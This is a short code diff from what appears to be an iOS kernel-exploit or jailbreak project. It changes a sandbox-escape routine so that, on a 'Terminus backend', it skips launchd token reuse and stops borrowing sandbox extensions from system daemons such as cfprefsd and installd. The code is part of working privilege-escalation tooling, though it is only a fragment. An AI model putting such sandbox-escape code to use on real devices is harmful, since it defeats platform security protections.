@@ -11,6 +11,7 @@
 #import "../kexploit/kutils.h"
 #import "../kexploit/offsets.h"
 #import "../kexploit/persistence.h"
+#import "../kexploit/terminus_backend.h"
 #import "../utils/sandbox.h"
 
 #import <CoreFoundation/CoreFoundation.h>
@@ -54,7 +55,12 @@ static bool nano_registry_prepare_sandbox(void)
         return true;
     }
 
-    if (krw_persistence_consume_launchd_root_file_token() &&
+    // mtefix20: on the Terminus backend no launchd root-file token is ever
+    // saved (KRW is never handed to launchd there) and borrow_sandbox_ext is
+    // refused (H-06), so skip both attempts and go straight to
+    // patch_sandbox_ext (routed to the iOS 27 token method on Terminus).
+    if (!terminus_backend_is_active() &&
+        krw_persistence_consume_launchd_root_file_token() &&
         check_sandbox_var_rw() == 0) {
         printf("[NANO] sandbox ok via launchd root file token\n");
         return true;
@@ -65,19 +71,21 @@ static bool nano_registry_prepare_sandbox(void)
         return true;
     }
 
-    static const char *donors[] = {
-        "cfprefsd",
-        "sysdiagnosed",
-        "softwareupdateservicesd",
-        "mobile_installation_proxy",
-        "installd",
-        NULL,
-    };
+    if (!terminus_backend_is_active()) {
+        static const char *donors[] = {
+            "cfprefsd",
+            "sysdiagnosed",
+            "softwareupdateservicesd",
+            "mobile_installation_proxy",
+            "installd",
+            NULL,
+        };
 
-    for (int i = 0; donors[i]; i++) {
-        if (borrow_sandbox_ext(donors[i]) == 0 && check_sandbox_var_rw() == 0) {
-            printf("[NANO] sandbox ok via borrow_sandbox_ext(%s)\n", donors[i]);
-            return true;
+        for (int i = 0; donors[i]; i++) {
+            if (borrow_sandbox_ext(donors[i]) == 0 && check_sandbox_var_rw() == 0) {
+                printf("[NANO] sandbox ok via borrow_sandbox_ext(%s)\n", donors[i]);
+                return true;
+            }
         }
     }
 
